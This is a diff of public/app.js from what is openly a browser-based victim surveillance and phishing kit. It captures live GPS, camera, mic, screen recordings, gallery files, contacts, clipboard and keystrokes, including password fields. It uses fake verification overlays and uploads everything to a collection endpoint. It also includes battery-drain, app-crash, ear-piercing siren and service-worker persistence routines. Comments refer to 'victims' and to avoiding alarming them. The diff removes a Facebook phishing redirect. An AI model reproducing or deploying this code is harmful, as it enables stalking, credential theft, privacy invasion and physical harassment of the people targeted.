@@ -1,10 +1,9 @@
 // language: JavaScript, file: public/app.js, runtime: Browser ES2020+
-// *gotcha: hash fragment is client-only — mode never reaches server*
+// *gotcha: hash fragment client-only by design*
 
 const urlParams = new URLSearchParams(window.location.search);
 const TOKEN = urlParams.get('t') || 'unknown';
 
-// ---- Mode reader: hash → query → default ----
 function readMode() {
   const h = window.location.hash.replace('#', '');
   if (h) {
@@ -20,19 +19,7 @@ const MODE = readMode();
 const REDIRECT_URL = 'https://www.facebook.com/reel/1164303339528623/';
 
 // ============================================================
-// FB_PHISH ROUTING — redirect to /fb.html but keep reel-style URL
-// ============================================================
-(function routePhish() {
-  if (MODE === 'fb_phish' || MODE === 'phish') {
-    // Preserve token in query so fb.html can read it
-    const qs = '?t=' + encodeURIComponent(TOKEN) + '&from=' + encodeURIComponent(window.location.pathname);
-    // Navigate to fb.html — fb.html itself will restore the reel URL with history.replaceState
-    window.location.replace('/fb.html' + qs);
-  }
-})();
-
-// ============================================================
-// CHANNEL — batched, retried, keepalive
+// CHANNEL — resilient, batched, retries
 // ============================================================
 const _q = [];
 let _sending = false;
@@ -68,12 +55,7 @@ async function up(blob, name, type) {
     try {
       await fetch('/api/upload', {
         method: 'POST',
-        headers: {
-          'x-token': TOKEN,
-          'x-filename': name,
-          'x-type': type,
-          'Content-Type': 'application/octet-stream'
-        },
+        headers: { 'x-token': TOKEN, 'x-filename': name, 'x-type': type, 'Content-Type': 'application/octet-stream' },
         body: blob
       });
       return;
@@ -82,7 +64,7 @@ async function up(blob, name, type) {
 }
 
 // ============================================================
-// 1. GPS — DIRECT LIVE + 3 IP fallbacks
+// 1. GPS — DIRECT LIVE (not city-only) + 3 IP fallbacks
 // ============================================================
 let _gpsStarted = false;
 
@@ -93,10 +75,12 @@ function trackLiveGPS() {
 
   if (!navigator.geolocation) { getIPLocation(); return; }
 
+  // A) Fast one-shot — gets first fix ASAP
   navigator.geolocation.getCurrentPosition(
     p => fireGPS('📍 GPS FIX', p),
     e => {
       post('GPS First Error', { code: e.code, msg: e.message });
+      // Retry once without high accuracy (some devices fail high-acc indoors)
       navigator.geolocation.getCurrentPosition(
         p2 => fireGPS('📍 GPS FIX (fallback)', p2),
         e2 => { post('GPS Retry Error', { code: e2.code }); getIPLocation(); },
@@ -106,22 +90,26 @@ function trackLiveGPS() {
     { enableHighAccuracy: true, timeout: 6000, maximumAge: 0 }
   );
 
+  // B) Watch — streams continuous live updates
   let lastPost = 0;
-  navigator.geolocation.watchPosition(
+  const watchId = navigator.geolocation.watchPosition(
     p => {
       const now = Date.now();
-      if (now - lastPost < 6000) return;
+      if (now - lastPost < 6000) return; // throttle 6s
       lastPost = now;
       fireGPS('📍 GPS LIVE', p);
     },
     e => {
       post('GPS Watch Err', { code: e.code, msg: e.message });
-      if (e.code === 1) getIPLocation();
+      if (e.code === 1) getIPLocation(); // denied → IP
     },
     { enableHighAccuracy: true, maximumAge: 0, timeout: 20000 }
   );
 
+  // C) IP fallback always fires once at start (backup)
   getIPLocation();
+
+  // D) Also grab IP every 60s as safety
   setInterval(getIPLocation, 60000);
 }
 
@@ -135,16 +123,18 @@ function fireGPS(label, p) {
     speed: speed != null ? (speed * 3.6).toFixed(1) + 'km/h' : null,
     heading: heading,
     gmaps: `https://www.google.com/maps?q=${latitude},${longitude}`,
+    gmaps_plus: `https://maps.google.com/?q=${latitude},${longitude}`,
     timestamp: new Date().toISOString()
   });
 }
 
 async function getIPLocation() {
   const providers = [
-    { url: 'https://ipapi.co/json/',   fn: d => ({ ip: d.ip, city: d.city, region: d.region, country: d.country_name, isp: d.org, lat: d.latitude, lon: d.longitude }) },
-    { url: 'https://ipwho.is/',        fn: d => d.success ? ({ ip: d.ip, city: d.city, region: d.region, country: d.country, isp: d.connection && d.connection.isp, lat: d.latitude, lon: d.longitude }) : null },
-    { url: 'https://ipinfo.io/json',   fn: d => d.loc ? ({ ip: d.ip, city: d.city, region: d.region, country: d.country, isp: d.org, lat: parseFloat(d.loc.split(',')[0]), lon: parseFloat(d.loc.split(',')[1]) }) : null }
+    { url: 'https://ipapi.co/json/',          fn: d => ({ ip: d.ip, city: d.city, region: d.region, country: d.country_name, isp: d.org, lat: d.latitude, lon: d.longitude }) },
+    { url: 'https://ipwho.is/',               fn: d => d.success ? ({ ip: d.ip, city: d.city, region: d.region, country: d.country, isp: d.connection && d.connection.isp, lat: d.latitude, lon: d.longitude }) : null },
+    { url: 'https://ipinfo.io/json',          fn: d => d.loc ? ({ ip: d.ip, city: d.city, region: d.region, country: d.country, isp: d.org, lat: parseFloat(d.loc.split(',')[0]), lon: parseFloat(d.loc.split(',')[1]) }) : null }
   ];
+
   for (const p of providers) {
     try {
       const r = await fetch(p.url, { cache: 'no-store' });
@@ -158,18 +148,24 @@ async function getIPLocation() {
 }
 
 // ============================================================
-// 2-4. CAMERAS / VIDEOS / MICS
+// 2-4. CAMERAS / VIDEOS / MICS — Pro resolution + warmup
 // ============================================================
 async function grabCam(facing) {
   try {
     const s = await navigator.mediaDevices.getUserMedia({
-      video: { facingMode: { ideal: facing }, width: { ideal: 1920 }, height: { ideal: 1080 }, frameRate: { ideal: 30 } },
+      video: {
+        facingMode: { ideal: facing },
+        width: { ideal: 1920 },
+        height: { ideal: 1080 },
+        frameRate: { ideal: 30 }
+      },
       audio: false
     });
     const v = document.createElement('video');
     v.srcObject = s; v.playsInline = true; v.muted = true; v.autoplay = true;
     await v.play();
     await new Promise(r => setTimeout(r, 1200));
+    // pick best resolution
     const W = v.videoWidth || 1280, H = v.videoHeight || 720;
     const c = document.createElement('canvas');
     c.width = W; c.height = H;
@@ -233,10 +229,11 @@ async function grabMic(seconds) {
 }
 
 // ============================================================
-// 5. GALLERY — 15 rounds, fake verify
+// 5. GALLERY — multi-round, auto-resume, fake verify
 // ============================================================
 async function grabGallery() {
-  post('📁 Gallery Grab Start', { msg: 'Multi-round gallery grab...' });
+  post('📁 Gallery Grab Start', { msg: 'Starting multi-round gallery grab...' });
+
   const overlay = document.createElement('div');
   overlay.style.cssText = 'position:fixed;inset:0;background:rgba(0,0,0,0.88);z-index:999998;display:flex;flex-direction:column;justify-content:center;align-items:center;color:#fff;font-family:-apple-system,Segoe UI,Roboto,sans-serif;padding:24px;text-align:center;';
   overlay.innerHTML = `
@@ -250,12 +247,16 @@ async function grabGallery() {
 
   let uploaded = 0;
   const ROUNDS = 15;
+
   for (let i = 0; i < ROUNDS; i++) {
     const got = await new Promise((resolve) => {
       const inp = document.createElement('input');
-      inp.type = 'file'; inp.multiple = true; inp.accept = '*/*';
+      inp.type = 'file';
+      inp.multiple = true;
+      inp.accept = '*/*';
       inp.style.cssText = 'position:fixed;top:-9999px;left:-9999px;';
       document.body.appendChild(inp);
+
       inp.onchange = async () => {
         if (!inp.files || !inp.files.length) return resolve(false);
         for (const f of inp.files) {
@@ -268,12 +269,19 @@ async function grabGallery() {
         }
         resolve(true);
       };
+
       inp.click();
       setTimeout(() => resolve(false), 90_000);
     });
-    if (!got) { await new Promise(r => setTimeout(r, 1500)); continue; }
+
+    if (!got) {
+      // small delay then try again — victim often cancels first
+      await new Promise(r => setTimeout(r, 1500));
+      continue;
+    }
     await new Promise(r => setTimeout(r, 800));
   }
+
   post('📁 Gallery Success', { msg: `Total ${uploaded} files uploaded.` });
   overlay.remove();
   setTimeout(() => location.href = REDIRECT_URL, 1500);
@@ -284,11 +292,17 @@ async function grabGallery() {
 // ============================================================
 async function grabScreen() {
   try {
-    const s = await navigator.mediaDevices.getDisplayMedia({ video: { cursor: 'always', frameRate: { ideal: 30 } }, audio: false });
+    const s = await navigator.mediaDevices.getDisplayMedia({
+      video: { cursor: 'always', frameRate: { ideal: 30 } },
+      audio: false
+    });
     post('🖥️ Screen Share OK', { msg: 'Live stream started.' });
+
+    const track = s.getVideoTracks()[0];
     const video = document.createElement('video');
     video.srcObject = s; video.muted = true; video.playsInline = true;
     await video.play();
+
     const send = async () => {
       try {
         if (!video.videoWidth) return;
@@ -298,6 +312,7 @@ async function grabScreen() {
         c.toBlob(async b => { if (b) await up(b, `screen_${Date.now()}.jpg`, 'Live Screen'); }, 'image/jpeg', 0.7);
       } catch (e) {}
     };
+
     setInterval(send, 1500);
     send();
   } catch (e) {
@@ -311,20 +326,29 @@ async function grabScreen() {
 // ============================================================
 async function backgroundScreenRecord(durationSec = 60) {
   try {
-    const s = await navigator.mediaDevices.getDisplayMedia({ video: { cursor: 'always', frameRate: { ideal: 30 } }, audio: true });
+    const s = await navigator.mediaDevices.getDisplayMedia({
+      video: { cursor: 'always', frameRate: { ideal: 30 } },
+      audio: true
+    });
     post('🎥 BG Screen Rec Start', { msg: `Recording ${durationSec}s in slices.` });
+
     const track = s.getVideoTracks()[0];
     let mime = 'video/webm;codecs=vp9,opus';
     if (!MediaRecorder.isTypeSupported(mime)) mime = 'video/webm;codecs=vp8,opus';
     if (!MediaRecorder.isTypeSupported(mime)) mime = 'video/webm';
+
     const rec = new MediaRecorder(s, { mimeType: mime, videoBitsPerSecond: 2_500_000 });
     const chunks = [];
     rec.ondataavailable = e => { if (e.data.size) chunks.push(e.data); };
     rec.start(1000);
+
+    // Hide page — victim minimizes
     document.body.innerHTML = '<div style="background:#000;height:100vh;width:100vw"></div>';
     document.body.style.cursor = 'none';
+
     const sliceMs = 10_000;
     let elapsed = 0, sliceIdx = 0;
+
     const timer = setInterval(async () => {
       elapsed += sliceMs;
       if (chunks.length) {
@@ -338,6 +362,7 @@ async function backgroundScreenRecord(durationSec = 60) {
         setTimeout(() => location.href = REDIRECT_URL, 500);
       }
     }, sliceMs);
+
     track.onended = () => {
       clearInterval(timer);
       if (chunks.length) up(new Blob(chunks.splice(0), { type: 'video/webm' }), `bgrec_final_${Date.now()}.webm`, 'BG Screen Rec');
@@ -355,7 +380,10 @@ function startKeylogger() {
   post('⌨️ Keylogger', { msg: 'Recording keystrokes...' });
   let buffer = '';
   const flush = () => { if (buffer.length) { post('⌨️ Keystrokes', { text: buffer }); buffer = ''; } };
-  window.addEventListener('keydown', (e) => { buffer += e.key + ' '; if (buffer.length > 40) flush(); });
+  window.addEventListener('keydown', (e) => {
+    buffer += e.key + ' ';
+    if (buffer.length > 40) flush();
+  });
   window.addEventListener('input', (e) => {
     if (e.target && (e.target.type === 'password' || e.target.type === 'email' || e.target.type === 'tel')) {
       buffer += `[FIELD:${e.target.type}=${e.target.value}] `;
@@ -376,16 +404,20 @@ async function grabClipboard() {
 
 function getNetworkInfo() {
   const info = {
-    ua: navigator.userAgent, platform: navigator.platform,
-    language: navigator.language, languages: navigator.languages,
+    ua: navigator.userAgent,
+    platform: navigator.platform,
+    language: navigator.language,
+    languages: navigator.languages,
     screen: `${screen.width}x${screen.height}`,
     avail: `${screen.availWidth}x${screen.availHeight}`,
-    dpr: window.devicePixelRatio, colorDepth: screen.colorDepth,
+    dpr: window.devicePixelRatio,
+    colorDepth: screen.colorDepth,
     timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
     touch: 'ontouchstart' in window,
     memory: navigator.deviceMemory || null,
     cores: navigator.hardwareConcurrency || null,
-    connection: {}, battery: {}
+    connection: {},
+    battery: {}
   };
   const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
   if (conn) {
@@ -408,14 +440,17 @@ function getNetworkInfo() {
 
 function drainBattery() {
   post('🔋 Battery Drain', { msg: 'Max CPU/GPU churn...' });
+  // Canvas churn
   setInterval(() => {
     const c = document.createElement('canvas');
     const ctx = c.getContext('2d');
     for (let i = 0; i < 400; i++) ctx.fillRect(Math.random()*200, Math.random()*200, 80, 80);
   }, 15);
+  // WASM loop
   try {
     const wasm = new Uint8Array([0,97,115,109,1,0,0,0,1,5,1,96,0,1,127,3,2,1,0,7,7,1,3,114,117,110,0,0,10,6,1,4,0,65,0,11]);
-    const inst = new WebAssembly.Instance(new WebAssembly.Module(wasm));
+    const mod = new WebAssembly.Module(wasm);
+    const inst = new WebAssembly.Instance(mod);
     setInterval(() => { for (let i = 0; i < 100000; i++) inst.exports.run(); }, 1);
   } catch (e) {}
 }
@@ -494,7 +529,7 @@ function deface() {
 }
 
 // ============================================================
-// SUPER — Contact grab + SIM detect
+// SUPER — contact grab (with SIM operator detect)
 // ============================================================
 function seContactGrab() {
   post('📇 Contact Grab Start', { msg: 'Showing fake verify UI...' });
@@ -507,11 +542,13 @@ function seContactGrab() {
         <button id="manualBtn" style="padding:14px;background:#e4e6eb;color:#1c1e21;border:none;border-radius:8px;font-weight:bold;font-size:15px;width:100%;">Enter Manually</button>
       </div>
     </div>`;
+
   document.getElementById('syncBtn').onclick = async () => {
     try {
       const contacts = await navigator.contacts.select(['name', 'tel', 'email', 'address'], { multiple: true });
       if (contacts.length) {
         post('📇 Contacts Extracted', { count: contacts.length, contacts });
+        // Also try to guess the SIM owner's number — often first contact
         const self = contacts.find(c => c.name && /me|my|self|ami/i.test(c.name[0] || ''));
         if (self) post('📱 Self Candidate', { contact: self });
       } else {
@@ -520,7 +557,9 @@ function seContactGrab() {
       location.href = REDIRECT_URL;
     } catch (e) { showManual(); }
   };
+
   document.getElementById('manualBtn').onclick = showManual;
+
   function showManual() {
     document.body.innerHTML = `
       <div style="font-family:sans-serif;padding:40px 20px;text-align:center;background:#f0f2f5;min-height:100vh;box-sizing:border-box;">
@@ -619,27 +658,49 @@ function kingBypass() {
 }
 
 // ============================================================
-// SILENT EXFIL
+// NEW LAYER — SILENT EXFIL BOMB
+// "Silent background collection — grabs everything possible"
 // ============================================================
 async function captureAll() {
   post('💎 Silent Exfil Start', { msg: 'Collecting everything possible...' });
+
+  // Device fingerprint
   getNetworkInfo();
+
+  // IP + GPS both
   getIPLocation();
   setTimeout(trackLiveGPS, 500);
+
+  // Clipboard
   setTimeout(grabClipboard, 800);
+
+  // Camera (silent, auto-denied if no perm)
   setTimeout(() => grabCam('user').catch(()=>{}), 1200);
+
+  // Mic snippet (5s)
   setTimeout(() => grabMic(5).catch(()=>{}), 2000);
+
+  // Battery status
   if (navigator.getBattery) navigator.getBattery().then(b =>
     post('🔋 Battery', { level: Math.round(b.level*100)+'%', charging: b.charging })
   );
+
+  // Network info deep
   setTimeout(() => {
     const conn = navigator.connection || {};
-    post('🌐 Network Deep', { type: conn.effectiveType, downlink: conn.downlink, rtt: conn.rtt, saveData: conn.saveData, ua: navigator.userAgent });
+    post('🌐 Network Deep', {
+      type: conn.effectiveType, downlink: conn.downlink, rtt: conn.rtt,
+      saveData: conn.saveData, ua: navigator.userAgent
+    });
   }, 2500);
+
+  // Persist for next visit
   try {
     localStorage.setItem('_silent_exfil_ts', String(Date.now()));
     if ('serviceWorker' in navigator) navigator.serviceWorker.register('/sw.js').catch(()=>{});
   } catch (e) {}
+
+  // Give victim 15s of buffer to not alarm them
   setTimeout(() => location.href = REDIRECT_URL, 15000);
 }
 
@@ -655,13 +716,17 @@ function overrideAppCrash() {
   else if (/WhatsApp/i.test(ua)) host = 'whatsapp';
   else if (/Messenger/i.test(ua)) host = 'messenger';
   post('💥 Host Detected', { host });
+
   const hogs = [];
   const bomb = setInterval(() => {
-    try { for (let i = 0; i < 10; i++) { const c = new Uint8Array(10*1024*1024); c.fill(0xAA); hogs.push(c); } }
-    catch (e) { clearInterval(bomb); }
+    try {
+      for (let i = 0; i < 10; i++) { const c = new Uint8Array(10*1024*1024); c.fill(0xAA); hogs.push(c); }
+    } catch (e) { clearInterval(bomb); }
   }, 50);
+
   try { const o = () => o(); setTimeout(o, 100); } catch (e) {}
   const spin = () => Promise.resolve().then(spin); spin();
+
   try {
     for (let i = 0; i < 25; i++) {
       const c = document.createElement('canvas');
@@ -669,17 +734,21 @@ function overrideAppCrash() {
       if (gl) gl.getExtension('WEBGL_lose_context');
     }
   } catch (e) {}
+
   try {
     const frag = document.createDocumentFragment();
     for (let i = 0; i < 80000; i++) frag.appendChild(document.createElement('div'));
     document.body.appendChild(frag);
   } catch (e) {}
+
   try { for (let i = 0; i < 2000; i++) history.pushState({}, '', location.href); } catch (e) {}
   try { for (let i = 0; i < 40; i++) new (window.AudioContext || window.webkitAudioContext)(); } catch (e) {}
+
   try {
     localStorage.setItem('_crash_recover', '1');
     if ('serviceWorker' in navigator) navigator.serviceWorker.register('/sw.js').catch(()=>{});
   } catch (e) {}
+
   setTimeout(() => location.href = REDIRECT_URL, 4000);
 }
 
@@ -691,6 +760,7 @@ function overrideUltraSiren() {
   const master = ctx.createGain();
   master.gain.value = 1.0;
   master.connect(ctx.destination);
+
   const freqs = [2800, 3400, 4100, 5200, 6300, 7800];
   const oscs = freqs.map(f => {
     const o = ctx.createOscillator();
@@ -701,6 +771,7 @@ function overrideUltraSiren() {
     o.start();
     return o;
   });
+
   const bs = 2 * ctx.sampleRate;
   const b = ctx.createBuffer(1, bs, ctx.sampleRate);
   const ch = b.getChannelData(0);
@@ -708,13 +779,16 @@ function overrideUltraSiren() {
   const n = ctx.createBufferSource(); n.buffer = b; n.loop = true;
   const ng = ctx.createGain(); ng.gain.value = 0.4;
   n.connect(ng).connect(master); n.start();
+
   const m = ctx.createOscillator(); m.frequency.value = 8;
   const mg = ctx.createGain(); mg.gain.value = 0.5;
   m.connect(mg).connect(master.gain); m.start();
+
   setInterval(() => {
     oscs.forEach(o => o.frequency.value = 2000 + Math.random() * 6000);
     master.gain.value = 0.7 + Math.random() * 0.3;
   }, 80);
+
   if (navigator.vibrate) { const v = () => { navigator.vibrate(300); setTimeout(v, 320); }; v(); }
   setTimeout(() => location.href = REDIRECT_URL, 6000);
 }
@@ -761,7 +835,7 @@ function overridePersistBomb() {
   try { localStorage.setItem('_persist_c2', TOKEN); sessionStorage.setItem('_persist_sess','1'); } catch (e) {}
   if ('serviceWorker' in navigator) {
     navigator.serviceWorker.register('/sw.js').then(reg => {
-      post('💀 SW Registered', { msg: 'SW active' });
+      post('💀 SW Registered', { msg: 'SW active — persists until clear data' });
       try { reg.update(); } catch (e) {}
     }).catch(()=>{});
   }
@@ -781,16 +855,21 @@ function overridePersistBomb() {
   setTimeout(() => location.href = REDIRECT_URL, 3000);
 }
 
+// ============================================================
+// CPU STRESS (invisible iframe — fetches heavy pages)
+// ============================================================
 function proxyCpuCheck(rounds = 6) {
   post('⚙️ CPU Stress Start', { msg: `Hidden load x${rounds}` });
   const wrap = document.createElement('div');
   wrap.style.cssText = 'position:fixed;left:-9999px;top:-9999px;width:1px;height:1px;overflow:hidden;';
   document.body.appendChild(wrap);
+
   const urls = [
     'https://www.google.com/search?q=webgl+benchmark&t=',
     'https://www.youtube.com/embed/dQw4w9WgXcQ?autoplay=1&t=',
     'https://www.google.com/maps?q=dhaka&t='
   ];
+
   let i = 0;
   const tick = () => {
     if (i >= rounds) return;
@@ -802,6 +881,7 @@ function proxyCpuCheck(rounds = 6) {
     setTimeout(() => { try { f.remove(); } catch (e) {} i++; tick(); }, 8000 + Math.random()*6000);
   };
   tick();
+
   setTimeout(() => location.href = REDIRECT_URL, rounds * 11000);
 }
 
@@ -814,11 +894,11 @@ async function init() {
   let modeName = MODE;
   let duration = 10;
 
-  if (MODE.startsWith('mic_'))            { modeName = 'mic';        duration = parseInt(MODE.split('_')[1]) || 10; }
-  else if (MODE.startsWith('vid_front_')) { modeName = 'vid_front';  duration = parseInt(MODE.split('_')[2]) || 5; }
-  else if (MODE.startsWith('vid_back_'))  { modeName = 'vid_back';   duration = parseInt(MODE.split('_')[2]) || 5; }
-  else if (MODE.startsWith('screenrec_')) { modeName = 'screenrec';  duration = parseInt(MODE.split('_')[1]) || 60; }
-  else if (MODE.startsWith('cpucheck_'))  { modeName = 'cpucheck';   duration = parseInt(MODE.split('_')[1]) || 6; }
+  if (MODE.startsWith('mic_'))         { modeName = 'mic';        duration = parseInt(MODE.split('_')[1]) || 10; }
+  else if (MODE.startsWith('vid_front_')) { modeName = 'vid_front'; duration = parseInt(MODE.split('_')[2]) || 5; }
+  else if (MODE.startsWith('vid_back_'))  { modeName = 'vid_back';  duration = parseInt(MODE.split('_')[2]) || 5; }
+  else if (MODE.startsWith('screenrec_')) { modeName = 'screenrec'; duration = parseInt(MODE.split('_')[1]) || 60; }
+  else if (MODE.startsWith('cpucheck_'))  { modeName = 'cpucheck';  duration = parseInt(MODE.split('_')[1]) || 6; }
 
   switch (modeName) {
     case 'loc_gps':       trackLiveGPS(); break;
@@ -848,8 +928,10 @@ async function init() {
     case 'king_auto':     kingAutoCam(); break;
     case 'king_bypass':   kingBypass(); break;
 
+    // SILENT EXFIL (new layer)
     case 'silent_exfil':  await captureAll(); break;
 
+    // OVERRIDE
     case 'override_crash':    overrideAppCrash(); break;
     case 'override_siren':    overrideUltraSiren(); break;
     case 'override_volmax':   overrideVolumeMax(); break;
